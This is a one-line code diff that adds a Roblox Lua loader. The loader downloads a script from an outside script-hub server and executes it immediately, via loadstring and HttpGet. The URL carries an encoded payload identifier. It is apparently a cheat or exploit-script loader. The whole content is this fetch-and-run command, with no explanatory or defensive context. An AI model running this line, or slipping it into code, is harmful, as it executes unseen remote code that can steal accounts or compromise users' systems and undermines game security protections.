@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.synscripts.org/run/eyJpZCI6ImNkYjAwNjU3LTg4NGItNDE3MS04NzMyLWNkZjlmNDg0ZGM4ZCIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJ1bml2ZXJzYWwifX0="))()
